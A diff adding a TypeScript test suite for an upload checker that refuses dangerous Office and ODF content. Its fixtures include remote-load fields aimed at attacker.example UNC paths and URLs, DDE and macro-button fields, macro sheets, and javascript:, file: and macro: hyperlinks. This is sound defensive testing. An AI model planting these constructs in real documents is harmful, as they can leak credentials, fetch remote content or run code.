@@ -1,0 +1,248 @@
+import { describe, expect, it } from "vitest";
+import { DEFAULT_BOUNDS } from "../config/config.js";
+import { checkUpload } from "./check.js";
+import { odf, PPTX_MAIN, XLSX_MAIN, zip, type TestEntry } from "./testing.js";
+
+/** The production limits at the default bounds: inflate budget four times the largest upload. */
+const LIMITS = { inflateBytes: 4 * DEFAULT_BOUNDS.uploadBytes };
+const check = (extension: string, bytes: Uint8Array): string | undefined => checkUpload(extension, bytes, LIMITS)?.message;
+const OOXML = "application/vnd.openxmlformats-officedocument.";
+const DOCX_MAIN = `${OOXML}wordprocessingml.document.main+xml`;
+const ODT = "application/vnd.oasis.opendocument.text";
+const R = "http://schemas.openxmlformats.org/officeDocument/2006/relationships";
+const W = 'xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"';
+const UNSAFE = "has a hyperlink that is not http, https or mailto";
+const REMOTE = "contains a field that loads content from outside the document";
+
+/** An OOXML package: `[Content_Types].xml` with the main part, `types` (Default or Override elements), then the entries. */
+function ooxml(main: string, mainPart: string, entries: readonly TestEntry[], types: readonly string[] = [], body = "<root/>"): Buffer {
+  return zip([
+    {
+      name: "[Content_Types].xml",
+      data: [
+        '<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">',
+        '<Default Extension="xml" ContentType="application/xml"/>',
+        '<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>',
+        '<Default Extension="png" ContentType="image/png"/>',
+        `<Override PartName="/${mainPart}" ContentType="${main}"/>`,
+        ...types,
+        "</Types>",
+      ].join(""),
+    },
+    { name: mainPart, data: body },
+    ...entries,
+  ]);
+}
+
+const docx = (body: string, entries: readonly TestEntry[] = [], types: readonly string[] = []): Buffer => ooxml(DOCX_MAIN, "word/document.xml", entries, types, body);
+const xlsx = (entries: readonly TestEntry[] = [], types: readonly string[] = []): Buffer => ooxml(XLSX_MAIN, "xl/workbook.xml", entries, types, "<workbook/>");
+const pptx = (entries: readonly TestEntry[] = [], types: readonly string[] = []): Buffer => ooxml(PPTX_MAIN, "ppt/presentation.xml", entries, types, "<p:presentation/>");
+const rels = (name: string, ...relationships: string[]): TestEntry => ({ name, data: `<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">${relationships.join("")}</Relationships>` });
+const document = (inner: string): string => `<w:document ${W}><w:body><w:p>${inner}</w:p></w:body></w:document>`;
+const simple = (instr: string): string => document(`<w:fldSimple w:instr="${instr}"/>`);
+/** A complex field whose code is split into the given runs. */
+const complex = (...runs: string[]): string =>
+  document(
+    `<w:r><w:fldChar w:fldCharType="begin"/></w:r>${runs.map((run) => `<w:r><w:instrText xml:space="preserve">${run}</w:instrText></w:r>`).join("")}<w:r><w:fldChar w:fldCharType="separate"/></w:r><w:r><w:t>x</w:t></w:r><w:r><w:fldChar w:fldCharType="end"/></w:r>`,
+  );
+const hyperlinkRel = (target: string): Buffer =>
+  docx(document('<w:hyperlink r:id="rId9" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"/>'), [
+    rels("word/_rels/document.xml.rels", `<Relationship Id="rId9" Type="${R}/hyperlink" Target="${target}" TargetMode="External"/>`),
+  ]);
+const odtLink = (href: string): Buffer =>
+  odf(ODT, [{ name: "styles.xml", data: `<office:document-styles xmlns:text="urn:oasis:names:tc:opendocument:xmlns:text:1.0" xmlns:xlink="http://www.w3.org/1999/xlink"><text:a xlink:href="${href}">x</text:a></office:document-styles>` }]);
+
+/** Milliseconds `checkUpload` takes, and its refusal. */
+function timed(extension: string, bytes: Uint8Array): { ms: number; message: string | undefined } {
+  const started = performance.now();
+  const message = check(extension, bytes);
+  return { ms: performance.now() - started, message };
+}
+
+describe("PRD-001.R65 review: Office fields are checked in linear time", () => {
+  it("PRD-001.R65 review: the review's field of a million spaces then 20,000 separate marks finishes at once", () => {
+    const doc = document(`<w:r><w:fldChar w:fldCharType="begin"/></w:r><w:r><w:instrText xml:space="preserve">${" ".repeat(1_000_000)}</w:instrText></w:r>${'<w:fldChar w:fldCharType="separate"/>'.repeat(20_000)}`);
+    const result = timed("docx", docx(doc));
+    expect(result.message).toBeUndefined();
+    expect(result.ms).toBeLessThan(1000);
+  });
+
+  it("PRD-001.R65 review: field shapes at the inflate limit each finish in under 1 s", () => {
+    const fill = (unit: string): string => unit.repeat(Math.floor((LIMITS.inflateBytes - 4096) / unit.length));
+    const shapes: Record<string, string> = {
+      "code runs between separate marks": fill('<w:instrText> x</w:instrText><w:fldChar w:fldCharType="separate"/>'),
+      "nested begins": fill('<w:fldChar w:fldCharType="begin"/><w:instrText>H</w:instrText>'),
+      "hyperlink switches": `<w:fldChar w:fldCharType="begin"/><w:instrText>HYPERLINK ${fill("\\l x ")}</w:instrText><w:fldChar w:fldCharType="end"/>`,
+      "simple fields": fill('<w:fldSimple w:instr=" HYPERLINK \\l x "/>'),
+    };
+    for (const [name, inner] of Object.entries(shapes)) {
+      const result = timed("docx", docx(document(inner)));
+      expect(result.message, name).not.toBe("docx expands past the check limit");
+      expect(result.ms, name).toBeLessThan(1000);
+    }
+  }, 60_000);
+});
+
+describe("PRD-001.R65 review: Office remote-load fields", () => {
+  it("PRD-001.R65 review: refuses fields that fetch or link content, in simple and complex fields, split runs and any case", () => {
+    expect(check("docx", docx(simple(" INCLUDEPICTURE &quot;\\\\attacker.example\\share\\x.png&quot; \\d ")))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", docx(simple(" includetext &quot;https://attacker.example/x.docx&quot; ")))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", docx(complex(" LI", 'NK Excel.Sheet.12 "\\\\attacker.example\\s\\a.xlsx" "Sheet1!R1C1" \\a ')))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", docx(complex(' "IMPORT" ', '"https://attacker.example/i.png"')))).toBe(`docx ${REMOTE}`);
+    expect(check("docx", docx(complex(" DDE", "AUTO excel x y ")))).toBe("docx contains a DDE field");
+    expect(check("docx", docx(complex(" MACROBUTTON Run Click ")))).toBe("docx binds a macro");
+  });
+
+  it("PRD-001.R65 review: a HYPERLINK field must target http, https, mailto or a place in the document", () => {
+    expect(check("docx", docx(complex(' HYPERLINK "https://example.com/a" ')))).toBeUndefined();
+    expect(check("docx", docx(complex(' HYPERLINK \\l "section" ')))).toBeUndefined();
+    expect(check("docx", docx(complex(' HYPERLINK \\o "tip" "mailto:a@example.com" ')))).toBeUndefined();
+    expect(check("docx", docx(complex(" PAGE ")))).toBeUndefined();
+    for (const target of ["javascript:alert(1)", "java", "file:///C:/x.exe", "\\\\\\\\attacker.example\\\\s"]) {
+      expect(check("docx", docx(complex(` HYPERLINK "${target}`, target === "java" ? 'script:x"' : '"'))), target).toBe(`docx ${UNSAFE}`);
+    }
+  });
+});
+
+describe("PRD-001.R65 review: macro sheets, add-ins and templates", () => {
+  it("PRD-001.R65 review: refuses an Excel 4.0 macro sheet by folder, relationship and content type", () => {
+    expect(check("xlsx", xlsx([{ name: "xl/macrosheets/sheet1.xml", data: "<xm:macrosheet/>" }]))).toBe("xlsx contains Excel 4.0 macro sheets");
+    expect(
+      check("xlsx", xlsx([rels("xl/_rels/workbook.xml.rels", '<Relationship Id="rId1" Type="http://schemas.microsoft.com/office/2006/relationships/xlMacrosheet" Target="worksheets/sheet1.xml"/>'), { name: "xl/worksheets/sheet1.xml", data: "<x/>" }])),
+    ).toBe("xlsx contains Excel 4.0 macro sheets");
+    expect(check("xlsx", xlsx([], ['<Override PartName="/xl/m.xml" ContentType="application/vnd.ms-excel.macrosheet+xml"/>']))).toBe("xlsx declares macro-enabled content");
+  });
+
+  it("PRD-001.R65 review: refuses Office add-ins and add-in packages", () => {
+    const taskpanes = rels("_rels/.rels", `<Relationship Id="rId1" Type="${R}/officeDocument" Target="word/document.xml"/><Relationship Id="rId2" Type="http://schemas.microsoft.com/office/2011/relationships/webextensiontaskpanes" Target="word/taskpanes.xml"/>`);
+    expect(check("docx", docx("<w:document/>", [taskpanes, { name: "word/taskpanes.xml", data: "<wetp:taskpanes/>" }]))).toBe("docx contains an Office add-in");
+    expect(check("docx", docx("<w:document/>", [{ name: "word/webextensions/webextension1.xml", data: "<we:webextension/>" }]))).toBe("docx contains an Office add-in");
+    expect(check("docx", docx("<w:document/>", [], ['<Override PartName="/word/w.xml" ContentType="application/vnd.ms-office.webextension+xml"/>']))).toBe("docx contains an Office add-in");
+    expect(check("xlsx", xlsx([], ['<Override PartName="/xl/a.xml" ContentType="application/vnd.ms-excel.addin.main+xml"/>']))).toBe("xlsx declares an add-in");
+  });
+
+  it("PRD-001.R65 review: refuses an attached template, by element or relationship", () => {
+    expect(check("docx", docx("<w:document/>", [{ name: "word/settings.xml", data: `<w:settings ${W}><w:attachedTemplate r:id="rId1"/></w:settings>` }]))).toBe(
+      "docx links an external template or object",
+    );
+    expect(check("docx", docx("<w:document/>", [rels("word/_rels/settings.xml.rels", `<Relationship Id="rId1" Type="${R}/attachedTemplate" Target="t.xml"/>`), { name: "word/t.xml", data: "<t/>" }]))).toBe(
+      "docx links an external template or object",
+    );
+  });
+});
+
+describe("PRD-001.R65 review: hyperlink schemes and macro folders", () => {
+  it("PRD-001.R65 review: an external hyperlink relationship must target http, https or mailto, or stay relative", () => {
+    for (const target of ["https://example.com/", "http://example.com/a?b#c", "mailto:a@example.com", "#bookmark", "other.docx"]) expect(check("docx", hyperlinkRel(target)), target).toBeUndefined();
+    const refused = ["javascript:alert(1)", "JaVa&#9;Script:x", "vbscript:x", "file:///C:/x.exe", "data:text/html,x", "macro:///Tools.Misc.Main", "vnd.sun.star.script:Lib.Mod.Run?language=Basic", ".uno:Open", "slot:5000", "service:com.example.Run", "\\\\attacker.example\\s", "//attacker.example/s", "C:\\x.exe", "javascript%3Aalert(1)"];
+    for (const target of refused) expect(check("docx", hyperlinkRel(target)), target).toBe(`docx ${UNSAFE}`);
+  });
+
+  it("PRD-001.R65 review: an ODF hyperlink must target http, https or mailto, or stay relative", () => {
+    for (const href of ["https://example.com/", "mailto:a@example.com", "#Bookmark", "../other.odt"]) expect(check("odt", odtLink(href)), href).toBeUndefined();
+    for (const href of ["macro:///Standard.Module1.Main", ".uno:Open", "slot:5000", "service:x", "javascript:x", "vnd.sun.star.script:x"]) expect(check("odt", odtLink(href)), href).toBe(`odt ${UNSAFE}`);
+  });
+
+  it("PRD-001.R65 review: refuses macro folders at any depth", () => {
+    expect(check("odt", odf(ODT, [{ name: "Object 1/content.xml", data: "<x/>" }, { name: "Object 1/Basic/Standard/Module1.xml", data: "<script:module/>" }]))).toBe("odt contains macros");
+    expect(check("odt", odf(ODT, [{ name: "Object 1/Scripts/python/x.py", data: "import os" }]))).toBe("odt contains macros");
+    expect(check("docx", docx("<w:document/>", [{ name: "word/sub/vbaData.bin", data: "x" }], ['<Default Extension="bin" ContentType="application/octet-stream"/>']))).toBe("docx contains a VBA macro project");
+  });
+});
+
+describe("PRD-001.R65 review: real Office content passes", () => {
+  const MEDIA: readonly [string, string, Buffer][] = [
+    ["mp4", "video/mp4", Buffer.from("\x00\x00\x00\x14ftypisom\x00\x00\x00\x00isom", "latin1")],
+    ["m4a", "audio/mp4", Buffer.from("\x00\x00\x00\x14ftypM4A \x00\x00\x00\x00M4A ", "latin1")],
+    ["wav", "audio/wav", Buffer.from("RIFF\x24\x00\x00\x00WAVEfmt ", "latin1")],
+    ["mov", "video/quicktime", Buffer.from("\x00\x00\x00\x14ftypqt  \x00\x00\x00\x00qt  ", "latin1")],
+  ];
+
+  it("PRD-001.R65 review: presentation audio and video under media/ with their type and signature", () => {
+    for (const [ext, type, data] of MEDIA) {
+      const linked = rels("ppt/slides/_rels/slide1.xml.rels", `<Relationship Id="rId1" Type="http://schemas.microsoft.com/office/2007/relationships/media" Target="../media/m.${ext}"/>`);
+      const media = (name: string, bytes: Buffer, declared = type): Buffer => pptx([linked, { name: "ppt/slides/slide1.xml", data: "<p:sld/>" }, { name, data: bytes }], [`<Default Extension="${ext}" ContentType="${declared}"/>`]);
+      expect(check("pptx", media(`ppt/media/m.${ext}`, data)), ext).toBeUndefined();
+      expect(check("pptx", media(`ppt/media/m.${ext}`, Buffer.from("MZ not media"))), ext).toBe("pptx holds an image part its content does not match");
+      expect(check("pptx", media(`ppt/other/m.${ext}`, data)), ext).toBe("pptx holds a part that is neither XML, an image, printer settings nor a font");
+      expect(check("pptx", media(`ppt/media/m.${ext}`, data, "application/octet-stream")), ext).toBe("pptx holds a part that is neither XML, an image, printer settings nor a font");
+    }
+  });
+
+  it("PRD-001.R65 review: HD Photo, tif and jpe images", () => {
+    const image = (name: string, type: string, data: Buffer): Buffer => pptx([{ name, data }], [`<Override PartName="/${name}" ContentType="${type}"/>`]);
+    expect(check("pptx", image("ppt/media/hdphoto1.wdp", "image/vnd.ms-photo", Buffer.from([0x49, 0x49, 0xbc, 0x01, 0x08, 0, 0, 0])))).toBeUndefined();
+    expect(check("pptx", image("ppt/media/hdphoto1.jxr", "image/vnd.ms-photo", Buffer.from([0x49, 0x49, 0xbc, 0x01, 0x08, 0, 0, 0])))).toBeUndefined();
+    expect(check("pptx", image("ppt/media/hdphoto1.wdp", "image/vnd.ms-photo", Buffer.from("MZ not a photo")))).toBe("pptx holds an image part its content does not match");
+    expect(check("pptx", image("ppt/media/hdphoto1.wdp", "image/png", Buffer.from([0x49, 0x49, 0xbc, 0x01, 0x08])))).toBe("pptx holds a part that is neither XML, an image, printer settings nor a font");
+    expect(check("docx", docx("<w:document/>", [{ name: "word/media/image1.tif", data: Buffer.from("II*\x00-sample", "latin1") }], ['<Default Extension="tif" ContentType="image/tiff"/>']))).toBeUndefined();
+    expect(check("docx", docx("<w:document/>", [{ name: "word/media/image1.jpe", data: Buffer.from("\xff\xd8\xff\xe0-sample", "latin1") }], ['<Default Extension="jpe" ContentType="image/jpeg"/>']))).toBeUndefined();
+  });
+
+  it("PRD-001.R65 review: an svg part with the standard DOCTYPE or a byte order mark; an svg DTD from elsewhere refuses", () => {
+    const svgPart = (svg: string): Buffer => docx("<w:document/>", [{ name: "word/media/image1.svg", data: svg }], ['<Default Extension="svg" ContentType="image/svg+xml"/>']);
+    const root = '<svg xmlns="http://www.w3.org/2000/svg"/>';
+    const standard = '<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd">';
+    expect(check("docx", svgPart(`<?xml version="1.0" encoding="UTF-8"?>${standard}${root}`))).toBeUndefined();
+    expect(check("docx", svgPart(`\ufeff${root}`))).toBeUndefined();
+    expect(check("docx", svgPart(`<!DOCTYPE svg>${root}`))).toBeUndefined();
+    for (const doctype of ['<!DOCTYPE svg SYSTEM "http://attacker.example/x.dtd">', '<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://attacker.example/x.dtd">', '<!DOCTYPE svg PUBLIC "-//X//Y//EN" "http://www.w3.org/x.dtd">', '<!DOCTYPE svg [<!ENTITY a "b">]>']) {
+      expect(check("svg", Buffer.from(`${doctype}${root}`)), doctype).toBe("svg must have an <svg> root element");
+      expect(check("docx", svgPart(`${doctype}${root}`)), doctype).toBe("docx holds an image part its content does not match");
+    }
+    expect(check("svg", Buffer.from(`${standard}${root}`))).toBeUndefined();
+  });
+
+  it("PRD-001.R65 review: a signed document: an empty signature origin and a scanned signature part", () => {
+    const signed = (origin: string, signature: string): Buffer =>
+      docx(
+        "<w:document/>",
+        [
+          rels("_rels/.rels", `<Relationship Id="rId1" Type="${R}/officeDocument" Target="word/document.xml"/><Relationship Id="rId2" Type="http://schemas.openxmlformats.org/package/2006/relationships/digital-signature/origin" Target="_xmlsignatures/origin.sigs"/>`),
+          { name: "_xmlsignatures/origin.sigs", data: origin },
+          rels("_xmlsignatures/_rels/origin.sigs.rels", '<Relationship Id="rId1" Type="http://schemas.openxmlformats.org/package/2006/relationships/digital-signature/signature" Target="sig1.xml"/>'),
+          { name: "_xmlsignatures/sig1.xml", data: signature },
+        ],
+        ['<Default Extension="sigs" ContentType="application/vnd.openxmlformats-package.digital-signature-origin"/>', '<Override PartName="/_xmlsignatures/sig1.xml" ContentType="application/vnd.openxmlformats-package.digital-signature-xmlsignature+xml"/>'],
+      );
+    const signature = '<Signature xmlns="http://www.w3.org/2000/09/xmldsig#"><SignedInfo><Reference URI="/word/document.xml?ContentType=x"/></SignedInfo></Signature>';
+    expect(check("docx", signed("", signature))).toBeUndefined();
+    expect(check("docx", signed("x", signature))).toBe("docx holds a part that is neither XML, an image, printer settings nor a font");
+    expect(check("docx", signed("", '<Signature><Object><a href="https://attacker.example/x"/></Object></Signature>'))).toBe("docx links a target outside the package");
+  });
+
+  it("PRD-001.R65 review: a chart's embedded workbook is checked in its own right, one level deep", () => {
+    const XLSX_TYPE = `${OOXML}spreadsheetml.sheet`;
+    const chart = (workbook: Buffer, name = "Microsoft_Excel_Worksheet.xlsx", type = XLSX_TYPE, linked = true): Buffer =>
+      pptx(
+        [
+          { name: "ppt/charts/chart1.xml", data: '<c:chartSpace xmlns:c="http://schemas.openxmlformats.org/drawingml/2006/chart" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"><c:externalData r:id="rId1"/></c:chartSpace>' },
+          ...(linked ? [rels("ppt/charts/_rels/chart1.xml.rels", `<Relationship Id="rId1" Type="${R}/package" Target="../embeddings/${name}"/>`)] : []),
+          { name: `ppt/embeddings/${name}`, data: workbook },
+        ],
+        [`<Override PartName="/ppt/charts/chart1.xml" ContentType="${OOXML}drawingml.chart+xml"/>`, `<Override PartName="/ppt/embeddings/${name}" ContentType="${type}"/>`],
+      );
+    expect(check("pptx", chart(xlsx()))).toBeUndefined();
+    expect(check("pptx", chart(xlsx([{ name: "xl/vbaProject.bin", data: "x" }])))).toBe("pptx embeds a xlsx that is refused: xlsx contains a VBA macro project");
+    expect(check("pptx", chart(xlsx([{ name: "xl/embeddings/inner.xlsx", data: xlsx() }], [`<Default Extension="xlsx" ContentType="${XLSX_TYPE}"/>`])))).toMatch(/embeds a package inside an embedded package|embeds an object that is not a raster image/u);
+    expect(check("pptx", chart(xlsx(), "Microsoft_Excel_Worksheet.xlsm", "application/vnd.ms-excel.sheet.macroEnabled.12"))).toBe("pptx embeds an object that is not a raster image");
+    expect(check("pptx", chart(xlsx(), "a.xlsm", XLSX_TYPE))).toBe("pptx embeds an object that is not a raster image");
+    expect(check("pptx", chart(xlsx(), "a.xlsx", "application/octet-stream"))).toBe("pptx embeds an object that is not a raster image");
+    expect(check("pptx", chart(xlsx(), "a.xlsx", XLSX_TYPE, false))).toBe("pptx embeds an object that is not a raster image");
+    expect(check("pptx", chart(Buffer.from("PK not a zip")))).toMatch(/^pptx embeds a xlsx that is refused: xlsx is not a well-formed package/u);
+  });
+});
+
+describe("PRD-001.R65 review: XML parts are read lazily and capped", () => {
+  it("PRD-001.R65 review: a part over a million tags refuses, and reading tags holds no list of them", () => {
+    const tagged = (count: number): Buffer => docx(`<w:document>${"<a/>".repeat(count - 2)}</w:document>`);
+    expect(check("docx", tagged(1_000_001))).toBe("docx has an unreadable XML part");
+    const bytes = tagged(1_000_000);
+    const before = process.memoryUsage().heapUsed;
+    const result = timed("docx", bytes);
+    const grown = process.memoryUsage().heapUsed - before;
+    expect(result.message).toBeUndefined();
+    expect(result.ms).toBeLessThan(1000);
+    expect(grown).toBeLessThan(100 * 1024 * 1024);
+  }, 30_000);
+});
